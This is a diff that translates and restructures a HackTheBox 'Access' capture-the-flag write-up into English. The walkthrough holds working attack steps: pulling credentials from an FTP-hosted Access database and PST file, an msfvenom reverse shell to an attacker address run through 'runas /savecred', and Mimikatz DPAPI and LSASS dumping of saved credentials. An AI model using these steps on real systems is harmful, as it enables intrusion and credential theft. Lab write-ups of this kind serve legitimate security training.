@@ -1,5 +1,4 @@
 ---
-hidden: true
 icon: windows
 ---
 
@@ -8,32 +7,33 @@ icon: windows
 {% embed url="https://app.hackthebox.com/machines/Access" %}
 
 {% hint style="warning" %}
-**Skills:**
+**Skills:**&#x20;
 
-*
+* FTP enumeration
+* Microsoft Access database extraction
+* PST analysis, Windows stored credentials
+* DPAPI.
 {% endhint %}
 
-## &#x20;Reconnaissance
+## Reconnaissance
 
-creacion espacio de trabajo
+Create a workspace and confirm the target is reachable.
 
 {% code overflow="wrap" %}
 ```bash
 mkdir Access
 cd !$
 
-mkt 
-
 ping -c 1 10.129.6.20
 settarget Access 10.129.6.20
 ```
 {% endcode %}
 
-vemos que es una maquina windows
+The target is a Windows host.
 
 <figure><img src="../../../.gitbook/assets/image (1485).png" alt=""><figcaption></figcaption></figure>
 
-scan nmap&#x20;
+Run a full TCP port scan.
 
 {% code overflow="wrap" %}
 ```bash
@@ -43,7 +43,7 @@ sudo nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.129.6.20 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1486).png" alt=""><figcaption></figcaption></figure>
 
-ports scan versioning 21,23,80
+The scan identifies FTP, Telnet, and HTTP on ports `21`, `23`, and `80`. Enumerate their service versions.
 
 {% code overflow="wrap" %}
 ```bash
@@ -53,7 +53,7 @@ nmap -sCV -p21,23,80 10.129.6.20 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1487).png" alt=""><figcaption></figcaption></figure>
 
-vemos que ftp anonymosu esta abierto
+Anonymous FTP access is enabled.
 
 {% code overflow="wrap" %}
 ```bash
@@ -61,15 +61,15 @@ ftp anonymous@10.129.6.20
 ```
 {% endcode %}
 
-y vemos dos carpetas backups y engineer
+The FTP server contains the `Backups` and `Engineer` directories.
 
 <figure><img src="../../../.gitbook/assets/image (1488).png" alt=""><figcaption></figcaption></figure>
 
-en backups hay un archivo back.mdb y en enginer un access control .zip (en modo binary el backup.mdb))
+Download `backup.mdb` from `Backups` in binary mode. Download `Access Control.zip` from `Engineer`.
 
 <figure><img src="../../../.gitbook/assets/image (1489).png" alt=""><figcaption></figcaption></figure>
 
-si hacemos este comando podemos ver todas las tablss de mdb&#x20;
+List the tables in the Microsoft Access database.
 
 {% code overflow="wrap" %}
 ```bash
@@ -79,7 +79,7 @@ mdb-tables backup.mdb
 
 <figure><img src="../../../.gitbook/assets/image (1490).png" alt=""><figcaption></figcaption></figure>
 
-vamos a crear los csv para cada tabla con el contenido&#x20;
+Export every table to CSV for review.
 
 {% code overflow="wrap" %}
 ```bash
@@ -91,7 +91,7 @@ done
 
 <figure><img src="../../../.gitbook/assets/image (1491).png" alt=""><figcaption></figcaption></figure>
 
-y vemos que hay un archivo auth\_user.csv con el contenido siguiente
+The `auth_user.csv` export contains credentials.
 
 {% code overflow="wrap" %}
 ```bash
@@ -104,7 +104,7 @@ id,username,password,Status,last_login,RoleID,Remark
 
 <figure><img src="../../../.gitbook/assets/image (1492).png" alt=""><figcaption></figcaption></figure>
 
-y descompimimosel zip con la contraseña de engineer
+Use the `engineer` password to extract the archive.
 
 {% code overflow="wrap" %}
 ```bash
@@ -114,13 +114,13 @@ access4u@security
 ```
 {% endcode %}
 
-y es un archivo&#x20;
+The archive contains an Outlook PST file.
 
 > Access Control.pst: Microsoft Outlook Personal Storage (>=2003, Unicode, version 23), dwReserved1=0x234, dwReserved2=0x22f3a, bidUnused=0000000000000000, dwUnique=0x39, 271360 bytes, bCryptMethod=1, CRC32 0x744a1e2e
 
 <figure><img src="../../../.gitbook/assets/image (1493).png" alt=""><figcaption></figcaption></figure>
 
-vamos ahora a decryptar el pst&#x20;
+Extract the PST messages.
 
 {% code overflow="wrap" %}
 ```bash
@@ -128,11 +128,11 @@ readpst -cv -e -o output Access\ Control.pst
 ```
 {% endcode %}
 
-se genera un aarchivo eml&#x20;
+This creates an `.eml` message.
 
 <figure><img src="../../../.gitbook/assets/image (1494).png" alt="" width="563"><figcaption></figcaption></figure>
 
-con este contenido&#x20;
+The email reveals the `security` account password.
 
 {% code overflow="wrap" %}
 ```bash
@@ -148,7 +148,7 @@ John
 
 <figure><img src="../../../.gitbook/assets/image (1495).png" alt=""><figcaption></figcaption></figure>
 
-* tenemos las contraseña 4Cc3ssC0ntr0ller para la cuenta security nos conectamos&#x20;
+Log in to Telnet as `security`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -161,23 +161,23 @@ telnet 10.129.6.20 23
 
 <figure><img src="../../../.gitbook/assets/image (1496).png" alt=""><figcaption></figcaption></figure>
 
-### Flag user.txt
+Retrieve `user.txt`.
 
 <figure><img src="../../../.gitbook/assets/image (1497).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Privilege escalation Stored Credentials (Runas)
+### Privilege escalation with stored credentials
 
-vemos podemos listar la contraseña de admin&#x20;
+List the credentials stored by Windows.
 
 {% code overflow="wrap" %}
 ```bash
-cmdkey /list
+cmdkey /list
 ```
 {% endcode %}
 
 <figure><img src="../../../.gitbook/assets/image (1500).png" alt=""><figcaption></figcaption></figure>
 
-entonces para explotarlo vamos a crear una shell
+The stored `ACCESS\Administrator` credentials can run a process with `runas /savecred`. Create a reverse shell payload.
 
 {% code overflow="wrap" %}
 ```bash
@@ -185,9 +185,7 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.15.2 LPORT=1234 -f exe > n
 ```
 {% endcode %}
 
-y nos la pasamos a la maquina victima&#x20;
-
-nos ponemos en escucha por el puerto 1234
+Transfer `nikos.exe` to the target. Then start a listener on port `1234`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -195,7 +193,7 @@ nc -nlvp 1234
 ```
 {% endcode %}
 
-y lanzamos esto&#x20;
+Run the payload as `ACCESS\Administrator`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -203,21 +201,21 @@ runas /savecred /user:ACCESS\Administrator "nikos.exe"
 ```
 {% endcode %}
 
-y somos amdin
+The callback runs as Administrator.
 
 <figure><img src="../../../.gitbook/assets/image (1501).png" alt=""><figcaption></figcaption></figure>
 
-flag root
+Retrieve `root.txt`.
 
 <figure><img src="../../../.gitbook/assets/image (1502).png" alt=""><figcaption></figcaption></figure>
 
-ahora dumpeamos con mimikats la contraseña
+### Recovering the saved administrator credential
 
-### Localizar los blobs de credenciales
+The saved credential is protected with DPAPI. Recover its secret from the `security` profile.
 
-Los blobs están en el perfil del usuario `security` (que es quien ejecutó `runas /savecred` originalmente). Hay que usar `/a` porque son archivos ocultos.
+#### Locate credential blobs
 
-cmd
+The blobs are in the `security` profile. Use `/a` because the files are hidden.
 
 {% code overflow="wrap" %}
 ```bash
@@ -225,16 +223,16 @@ dir /a C:\Users\security\AppData\Roaming\Microsoft\Credentials
 ```
 {% endcode %}
 
-* 0F16D9D2A97B325E559235F507B7AB01
-* 538 51AB168BE4BDB3A603DADE4F8CA81290
+* `0F16D9D2A97B325E559235F507B7AB01`
+* `51AB168BE4BDB3A603DADE4F8CA81290`
 
 <figure><img src="../../../.gitbook/assets/image (1503).png" alt=""><figcaption></figcaption></figure>
 
-El blob correcto es **`51AB168BE4BDB3A603DADE4F8CA81290`** porque su fecha (`08/22/2018`) coincide con la del archivo `.lnk` del escritorio público. El otro (`0F16D9D2...`) fue creado durante tus propias interacciones
+The correct blob is `51AB168BE4BDB3A603DADE4F8CA81290`. Its `08/22/2018` timestamp matches the Public Desktop `.lnk` file. The other blob was created during the assessment.
 
-### : Obtener el GUID de la master key
+#### Identify the master key GUID
 
-Mimikatz lee el blob y nos dice qué master key se necesita para descifrarlo.
+Inspect the blob to identify its required DPAPI master key.
 
 {% code overflow="wrap" %}
 ```bash
@@ -242,15 +240,15 @@ mimikatz.exe "dpapi::cred /in:C:\Users\security\AppData\Roaming\Microsoft\Creden
 ```
 {% endcode %}
 
-recuperamos el uid&#x20;
+Note the master key GUID.
 
 * guidMasterKey: 0792c32e-48a5-4fe3-8b43-d93d64590580
 
 <figure><img src="../../../.gitbook/assets/image (1504).png" alt=""><figcaption></figcaption></figure>
 
-### Buscar la master key en memoria
+#### Check LSASS for the master key
 
-Ejecutamos un volcado de las master keys DPAPI cargadas en LSASS.
+Dump DPAPI master keys loaded in LSASS.
 
 {% code overflow="wrap" %}
 ```bash
@@ -258,24 +256,24 @@ mimikatz.exe "privilege::debug" "sekurlsa::dpapi" "exit"
 ```
 {% endcode %}
 
-**Problema encontrado:** En el volcado **no aparece** el GUID `{0792c32e-...}`. Esto ocurre porque:
+The required GUID `{0792c32e-...}` is absent. This happens because:
 
-* La master key pertenece al perfil de **`security`**.
-* Ahora mismo estamos ejecutando como **`Administrator`**, en otra sesión.
-* La master key de `security` **no está cargada en memoria** en este contexto.
+* The master key belongs to the `security` profile.
+* The current session runs as `Administrator`.
+* The `security` master key is not loaded in this context.
 
-En el volcado solo vimos master keys de `Administrator` y `ACCESS$`:
+The dump only contains master keys for `Administrator` and `ACCESS$`.
 
 ```
 GUID : {9851d4a5-f9b1-4277-b4ee-188e11f8e997}   → Administrator
 GUID : {43ea2159-28dc-4507-90bd-751f19e7db5d}   → ACCESS$
 ```
 
-### Paso 4: Descifrar la master key desde disco (solución)
+#### Decrypt the master key from disk
 
-Como la master key no está en memoria, la desciframos **directamente del archivo en disco** usando la contraseña del usuario `security` (`4Cc3ssC0ntr0ller`), que ya conocemos.
+Decrypt the master key directly from disk. Use the known `security` password.
 
-Primero localizamos el archivo de la master key:
+First, locate the master key file.
 
 {% code overflow="wrap" %}
 ```bash
@@ -283,9 +281,11 @@ dir /a C:\Users\security\AppData\Roaming\Microsoft\Protect\S-1-5-21-953262931-56
 ```
 {% endcode %}
 
-📌 El SID termina en **`-1001`** (usuario `security`), no en `-500` (Administrator).
+{% hint style="info" %}
+The `security` SID ends with `-1001`. The Administrator SID ends with `-500`.
+{% endhint %}
 
-Luego desciframos la master key con Mimikatz:
+Decrypt the master key with Mimikatz.
 
 {% code overflow="wrap" %}
 ```bash
@@ -293,13 +293,13 @@ mimikatz.exe "dpapi::masterkey /in:C:\Users\security\AppData\Roaming\Microsoft\P
 ```
 {% endcode %}
 
-&#x20;**El SHA1 de la master key es:** `bf6d0654ef999c3ad5b09692944da3c0d0b68afe`
+The master key SHA-1 is `bf6d0654ef999c3ad5b09692944da3c0d0b68afe`.
 
 <figure><img src="../../../.gitbook/assets/image (1506).png" alt=""><figcaption></figcaption></figure>
 
-### Descifrar el blob de credencial
+#### Decrypt the credential blob
 
-Con el SHA1 de la master key ya podemos descifrar el blob y obtener la contraseña
+Use the master key SHA-1 to decrypt the credential blob and recover the saved password.
 
 {% code overflow="wrap" %}
 ```bash
